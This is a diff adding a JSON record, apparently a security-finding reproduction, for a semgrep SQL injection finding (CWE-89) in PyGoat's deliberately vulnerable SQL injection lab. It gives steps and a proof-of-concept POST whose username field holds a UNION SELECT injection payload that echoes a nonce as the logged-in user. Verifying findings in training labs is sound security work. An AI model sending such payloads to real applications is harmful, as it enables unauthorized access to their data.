@@ -1,0 +1,27 @@
+{
+  "target": "pygoat-sql-injection-lab",
+  "finding": {
+    "finding_id": "f6de28c0-0ad2-4988-a611-170c0ceebb00",
+    "tool": "semgrep",
+    "rule_id": "python.django.security.injection.sql.sql-injection-db-cursor-execute",
+    "cwe": "CWE-89",
+    "file": "dockerized_labs/sql_injection_lab/app.py",
+    "start_line": 46,
+    "end_line": 69
+  },
+  "steps": [
+    "Start PyGoat's SQL injection lab (dockerized_labs/sql_injection_lab) locally.",
+    "Send POST /lab with the form fields username=' UNION SELECT '<random text>', 'x' -- and password=x. app.py puts both into the f-string of the query at line 51 and runs it at line 57.",
+    "The UNION adds a row that the users table doesn't have, and the lab shows its first column under Logged in as, so the random text comes back as the logged-in user."
+  ],
+  "poc": {
+    "requests": [
+      {
+        "method": "POST",
+        "path": "/lab",
+        "form": {"username": "' UNION SELECT '{{nonce}}', 'x' --", "password": "x"}
+      }
+    ],
+    "success": {"status": 200, "body_contains": "<pre>{{nonce}}</pre>"}
+  }
+}
